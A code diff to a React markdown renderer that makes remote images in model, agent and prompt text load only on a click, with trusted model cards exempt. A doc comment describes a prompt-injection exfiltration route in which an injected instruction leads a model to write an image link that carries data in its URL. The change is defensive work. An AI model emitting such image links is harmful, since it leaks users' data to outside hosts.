@@ -1,4 +1,5 @@
-import { Fragment, type MouseEvent, type ReactNode } from 'react';
+import { createContext, Fragment, useContext, useState, type MouseEvent, type ReactNode } from 'react';
+import { ImageIcon } from 'lucide-react';
 import { useTranslation } from 'react-i18next';
 import { getChromeHost } from '@/lib/chromeHost';
 import { cn } from '@/lib/utils';
@@ -52,6 +53,40 @@ function openLink(event: MouseEvent<HTMLAnchorElement>, href: string) {
   if (!openExternal) return;
   event.preventDefault();
   void openExternal(href);
+}
+
+/**
+ * Remote images in model, agent and prompt text load on a click only: an injected
+ * instruction can make a model write ![](https://host/?data=...) and loading it sends
+ * the data away (analysis 2026-12-07). Model cards from Hugging Face load them directly.
+ */
+export type MarkdownImages = 'click' | 'load';
+const ImagesMode = createContext<MarkdownImages>('click');
+
+function MarkdownImage({ src, alt }: { src: string; alt: string }) {
+  const { t } = useTranslation();
+  const mode = useContext(ImagesMode);
+  const [shown, setShown] = useState(false);
+  if (mode === 'load' || shown) {
+    return <img src={src} alt={alt} loading="lazy" referrerPolicy="no-referrer" className="my-2 inline-block max-w-full rounded-md" />;
+  }
+  let host = src;
+  try {
+    host = new URL(src).host;
+  } catch {
+    // keep the whole address
+  }
+  return (
+    <button
+      type="button"
+      onClick={() => setShown(true)}
+      title={t('markdown.imageWhy', { url: src })}
+      className="my-1 inline-flex max-w-full items-center gap-1.5 rounded-md border border-dashed px-2 py-1 text-left text-xs text-muted-foreground hover:bg-muted"
+    >
+      <ImageIcon className="size-3.5 shrink-0" aria-hidden />
+      <span className="truncate">{t('markdown.imageLoad', { alt: alt || t('markdown.image'), host })}</span>
+    </button>
+  );
 }
 
 function Anchor({ href, children }: { href: string; children: ReactNode }) {
@@ -143,9 +178,7 @@ function renderInline(text: string, inLink = false): ReactNode[] {
         const href = urlEnd > close + 2 ? safeHref(text.slice(close + 2, urlEnd)) : null;
         if (href) {
           const alt = text.slice(index + 2, close);
-          out.push(
-            <img key={key++} src={href} alt={alt} loading="lazy" referrerPolicy="no-referrer" className="my-2 inline-block max-w-full rounded-md" />,
-          );
+          out.push(<MarkdownImage key={key++} src={href} alt={alt} />);
           index = urlEnd + 1;
           continue;
         }
@@ -314,10 +347,21 @@ function linesOf(text: string): ReactNode {
 }
 
 /** ``bare`` drops the framed box, for text that already sits in a bubble; ``small`` shrinks headings. */
-export function MarkdownView({ text, bare = false, small = false }: { text: string; bare?: boolean; small?: boolean }) {
+export function MarkdownView({
+  text,
+  bare = false,
+  small = false,
+  images = 'click',
+}: {
+  text: string;
+  bare?: boolean;
+  small?: boolean;
+  /** 'click' (default): remote images load on a click; 'load' only for trusted text such as model cards. */
+  images?: MarkdownImages;
+}) {
   const { t } = useTranslation();
   const blocks = parseBlocks(text);
-  return (
+  const body = (
     <div
       className={
         bare
@@ -401,4 +445,5 @@ export function MarkdownView({ text, bare = false, small = false }: { text: stri
       })}
     </div>
   );
+  return <ImagesMode.Provider value={images}>{body}</ImagesMode.Provider>;
 }
